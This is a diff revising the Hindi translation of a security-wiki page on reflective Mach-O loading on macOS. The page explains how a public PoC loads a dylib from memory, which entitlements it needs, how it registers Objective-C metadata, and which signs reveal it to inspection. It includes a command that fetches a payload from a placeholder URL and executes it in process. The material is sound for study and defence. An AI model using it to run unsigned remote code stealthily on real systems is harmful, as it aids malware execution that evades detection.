@@ -1,30 +1,30 @@
-# macOS पर Reflective Mach-O Loading
+# <span class="translation-source-anchor" id="reflective-mach-o-loading-on-macos"></span>macOS पर रिफ्लेक्टिव Mach-O लोडिंग
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Reflective loader अपने ही process में पहले से मौजूद bytes से Mach-O image map करता है, फिर payload file खोलने के लिए system loader से कहे बिना उसे link करता है और उसके initializers चलाता है। यह **in-process code execution** है, privilege escalation या remote-process injection primitive नहीं।<sup>[[2]](#references)</sup>
+रिफ्लेक्टिव लोडर अपने ही प्रोसेस में पहले से मौजूद बाइट्स से Mach-O इमेज मैप करता है, फिर पेलोड फ़ाइल खोलने के लिए सिस्टम लोडर से कहे बिना उसे लिंक करके उसके इनिशियलाइज़र चलाता है। यह **प्रोसेस के भीतर कोड निष्पादन** है, न कि विशेषाधिकार बढ़ाने या दूरस्थ प्रोसेस में इंजेक्शन करने की कोई विधि।<sup>[[2]](#references)</sup>
 
-हाल के macOS versions में, पुराना `NSCreateObjectFileImageFromMemory`/`NSLinkModule` path image को disk पर लिखता है। ReflectiveLoader में इसके बजाय Apple का पुराना dyld loading code शामिल है; Wardle ने macOS 15 और 26 पर इसे प्रदर्शित किया।<sup>[[2]](#references)[[3]](#references)</sup>
+हाल के macOS संस्करणों में, पुराना `NSCreateObjectFileImageFromMemory`/`NSLinkModule` तरीका इमेज को डिस्क पर लिखता है। इसके बजाय ReflectiveLoader, Apple dyld का पुराना लोडिंग कोड एम्बेड करता है; Wardle ने macOS 15 और 26 पर इसका प्रदर्शन किया।<sup>[[2]](#references)[[3]](#references)</sup>
 
-यदि loader Hardened Runtime का उपयोग करता है, तो unsigned in-memory code के लिए `com.apple.security.cs.allow-unsigned-executable-memory` या `com.apple.security.cs.disable-executable-page-protection` जैसी executable-memory exception चाहिए; अन्यथा code-signing enforcement execution को रोक देता है। यह loader की signing constraint है, elevation primitive नहीं। [macOS entitlements reference](../macos-security-protections/macos-dangerous-entitlements.md#comapplesecuritycsallow-unsigned-executable-memory) देखें।<sup>[[2]](#references)</sup>
+अगर लोडर Hardened Runtime का उपयोग करता है, तो उसकी बिना हस्ताक्षर वाली इन-मेमरी कोड को एक्ज़ीक्यूटेबल-मेमोरी अपवाद की ज़रूरत होती है, जैसे `com.apple.security.cs.allow-unsigned-executable-memory` या `com.apple.security.cs.disable-executable-page-protection`; अन्यथा कोड-साइनिंग प्रवर्तन निष्पादन को रोक देता है। यह लोडर के हस्ताक्षर की पाबंदी है, विशेषाधिकार बढ़ाने का कोई तरीका नहीं। [macOS एंटाइटलमेंट संदर्भ](../macos-security-protections/macos-dangerous-entitlements.md#comapplesecuritycsallow-unsigned-executable-memory) देखें।<sup>[[2]](#references)</sup>
 
-PoC के लिए ऐसा URL दें जो raw Mach-O **bundle, framework, या dylib** serve करता हो। इसका `main.mm` खाली downloads को अस्वीकार करता है और बताता है कि `LC_DYLD_CHAINED_FIXUPS` का उपयोग करने वाले payloads समर्थित नहीं हैं। Local pathname भी स्वीकार किया जाता है, लेकिन यह input fileless workflow नहीं है। URL वाला तरीका bytes को `NSData` में पढ़ता है और उसका buffer तथा length `custom_dlopen_from_memory` को देता है।<sup>[[4]](#references)</sup>
+PoC के लिए ऐसा URL दें जो कच्चा Mach-O **बंडल, फ़्रेमवर्क या dylib** सर्व करे। इसकी `main.mm` खाली डाउनलोड अस्वीकार करती है और बताती है कि `LC_DYLD_CHAINED_FIXUPS` का उपयोग करने वाले पेलोड समर्थित नहीं हैं। स्थानीय पाथनेम भी स्वीकार किया जाता है, लेकिन यह इनपुट फ़ाइल-रहित वर्कफ़्लो नहीं है। URL वाला रूप बाइट्स को `NSData` में पढ़ता है और उसका बफ़र तथा लंबाई `custom_dlopen_from_memory` को देता है।<sup>[[4]](#references)</sup>
 
 ```bash
 ./PoC 'https://example.invalid/payload.dylib'
 ```
 
-Embedded loader `ImageLoaderMachO::instantiateFromMemory` को कॉल करता है, फिर `image->link` को। यह `image->runInitializers` चलाने से पहले, linking के बाद Objective-C metadata register करता है; यह constructors execute करता है।<sup>[[5]](#references)</sup> Registration के बिना, Objective-C message भेजने वाला constructor `unrecognized selector sent to instance` error के साथ fail हो सकता है।<sup>[[3]](#references)</sup> [dyld के सामान्य image-loading flow](macos-library-injection/macos-dyld-process.md#flow) और [Mach-O sections reference](../macos-files-folders-and-binaries/universal-binaries-and-mach-o-format.md#objective-c-common-sections) देखें।
+एम्बेड किया गया लोडर `ImageLoaderMachO::instantiateFromMemory` को कॉल करता है, फिर `image->link`। यह Objective-C मेटाडेटा को लिंक करने के **बाद, लेकिन उससे पहले** पंजीकृत करता है`image->runInitializers`, जो कंस्ट्रक्टर चलाता है।<sup>[[5]](#references)</sup> पंजीकरण के बिना, Objective-C संदेश भेजने वाला कंस्ट्रक्टर `unrecognized selector sent to instance` त्रुटि के साथ विफल हो सकता है।<sup>[[3]](#references)</sup> [dyld की सामान्य इमेज-लोडिंग प्रक्रिया](macos-library-injection/macos-dyld-process.md#flow) देखें और [Mach-O सेक्शन संदर्भ](../macos-files-folders-and-binaries/universal-binaries-and-mach-o-format.md#objective-c-common-sections) भी।
 
-## Objective-C metadata सक्रिय करना
+## <span class="translation-source-anchor" id="activating-objective-c-metadata"></span>Objective-C मेटाडेटा सक्रिय करना
 
-सामान्य dyld loading के विपरीत, पुराने image loader को embed करने से payload का Objective-C metadata अपने-आप `libobjc` के लिए usable नहीं हो जाता।<sup>[[3]](#references)</sup> अनुकूलित LLVM JIT approach, mapped `__DATA` और `__DATA_CONST` Objective-C sections को scan करता है, फिर constructors चलने से पहले ये steps पूरे करता है:<sup>[[1]](#references)[[5]](#references)[[6]](#references)</sup>
+सामान्य dyld लोडिंग से अलग, पुराने इमेज लोडर को एम्बेड करने से पेलोड का Objective-C मेटाडेटा अपने-आप `libobjc` के लिए उपयोग योग्य नहीं बनता।<sup>[[3]](#references)</sup> LLVM JIT के अनुकूलित तरीके में मैप किए गए `__DATA` और `__DATA_CONST` Objective-C सेक्शन को स्कैन किया जाता है, फिर कंस्ट्रक्टर चलने से पहले ये चरण पूरे किए जाते हैं:<sup>[[1]](#references)[[5]](#references)[[6]](#references)</sup>
 
-1. `sizeof(SEL)` के steps में `__objc_selrefs` को traverse करें। प्रत्येक non-null selector का नाम `sel_getName` से प्राप्त करें, उसे `sel_registerName` में pass करें और section के pointer को canonical `SEL` से replace करें।
-2. `__objc_classlist` से classes collect करें और उन्हें `objc_readClassPair` से register करें; पहले superclass dependencies resolve करें।
-3. `__objc_classrefs` और `__objc_superrefs` में references को registered classes या metaclasses से rewrite करें, और `__objc_catlist` से category methods attach करें।
+1. `__objc_selrefs` में `sizeof(SEL)` के अंतराल से आगे बढ़ते हुए देखें। प्रत्येक गैर-शून्य सिलेक्टर का नाम `sel_getName` से प्राप्त करें, उसे `sel_registerName` में दें, और सेक्शन के पॉइंटर को कैनोनिकल `SEL` से बदलें।
+2. `__objc_classlist` से क्लासें इकट्ठा करें और सुपरक्लास निर्भरताएँ पहले हल करते हुए उन्हें `objc_readClassPair` से पंजीकृत करें।
+3. `__objc_classrefs` और `__objc_superrefs` के संदर्भों को पंजीकृत क्लासों या मेटाक्लासों से बदलें, और `__objc_catlist` से कैटेगरी मेथड जोड़ें।
 
-उदाहरण के लिए, `ObjCRuntime.cpp` में selector repair इसके equivalent है:<sup>[[6]](#references)</sup>
+उदाहरण के लिए, `ObjCRuntime.cpp` में सिलेक्टर की मरम्मत इसके बराबर है:<sup>[[6]](#references)</sup>
 
 ```objectivec
 for (uint8_t *cursor = sectionStart;
@@ -36,15 +36,15 @@ for (uint8_t *cursor = sectionStart;
 }
 ```
 
-PoC आंतरिक Objective-C runtime व्यवहार पर निर्भर करता है और Mach-O format की हर सुविधा का समर्थन नहीं करता, इसलिए इसका registration code एक implementation reference है, generic drop-in loader नहीं।<sup>[[1]](#references)[[4]](#references)[[6]](#references)</sup> Payload द्वारा परिभाषित classes के साथ-साथ संदर्भित Apple classes और methods के लिए भी registration आवश्यक है।<sup>[[3]](#references)</sup>
+यह PoC आंतरिक Objective-C रनटाइम व्यवहार पर निर्भर करता है और Mach-O फ़ॉर्मैट की हर सुविधा का समर्थन नहीं करता, इसलिए इसका पंजीकरण कोड किसी सामान्य, सीधे इस्तेमाल किए जा सकने वाले लोडर के बजाय कार्यान्वयन का संदर्भ है।<sup>[[1]](#references)[[4]](#references)[[6]](#references)</sup> पंजीकरण, संदर्भित Apple क्लासों और मेथडों के लिए भी ज़रूरी है और पेलोड द्वारा परिभाषित क्लासों के लिए भी।<sup>[[3]](#references)</sup>
 
-लेखक के परीक्षणों में reflectively loaded image, `dyld_all_image_infos` में दिखाई नहीं देता। इसके anonymous executable mappings, `vmmap` में unnamed `dylib` regions के रूप में दिखाई दे सकते हैं; sampled frames को `<unknown binary>` के रूप में दिखाया जा सकता है। ये निरीक्षण के संकेत हैं, इस loader से विश्वसनीय attribution नहीं; और किसी अन्य process की task जानकारी तक पहुंच entitlement-सीमित है। Process access की सीमाओं के लिए [macOS memory dumping](../macos-files-folders-and-binaries/macos-memory-dumping.md) देखें।<sup>[[3]](#references)</sup>
+लेखक के परीक्षणों में रिफ्लेक्टिव रूप से लोड की गई इमेज `dyld_all_image_infos` में दिखाई नहीं देती। इसके बजाय, इसकी अनाम निष्पादन योग्य मैपिंग `dylib` के बिना नाम वाले क्षेत्रों के रूप में `vmmap` में दिखाई दे सकती हैं; नमूने लिए गए फ़्रेम `<unknown binary>` के रूप में दिखाए जा सकते हैं। ये निरीक्षण के संकेत हैं, इस लोडर से विश्वसनीय रूप से जोड़ने का आधार नहीं, और किसी अन्य प्रक्रिया की टास्क जानकारी तक पहुँच एंटाइटलमेंट से सीमित होती है। प्रक्रिया-पहुँच संबंधी सीमाओं के लिए [macOS मेमोरी डंपिंग](../macos-files-folders-and-binaries/macos-memory-dumping.md) देखें।<sup>[[3]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [macOS पर LLVM JIT, Objective-C और Swift: ज्ञान-संग्रह](https://stanislaw.github.io/2018-09-03-llvm-jit-objc-and-swift-knowledge-dump.html)
-- [2] [macOS पर Reflective Code Loading को फिर से सक्षम करना (भाग I)](https://objective-see.org/blog/blog_0x7C.html)
-- [3] [macOS पर Reflective Code Loading को फिर से सक्षम करना (भाग II)](https://objective-see.org/blog/blog_0x82.html)
+- [1] [macOS पर LLVM JIT, Objective-C और Swift: ज्ञान का संकलन](https://stanislaw.github.io/2018-09-03-llvm-jit-objc-and-swift-knowledge-dump.html)
+- [2] [macOS पर रिफ्लेक्टिव कोड लोडिंग बहाल करना (भाग I)](https://objective-see.org/blog/blog_0x7C.html)
+- [3] [macOS पर रिफ्लेक्टिव कोड लोडिंग बहाल करना (भाग II)](https://objective-see.org/blog/blog_0x82.html)
 - [4] [ReflectiveLoader PoC main.mm](https://github.com/pwardle/ReflectiveLoader/blob/main/PoC/PoC/main.mm)
 - [5] [ReflectiveLoader custom_dlfcn.cpp](https://github.com/pwardle/ReflectiveLoader/blob/main/loader/src/custom_dlfcn.cpp)
 - [6] [ReflectiveLoader ObjCRuntime.cpp](https://github.com/pwardle/ReflectiveLoader/blob/main/loader/src/ObjCRuntime.cpp)
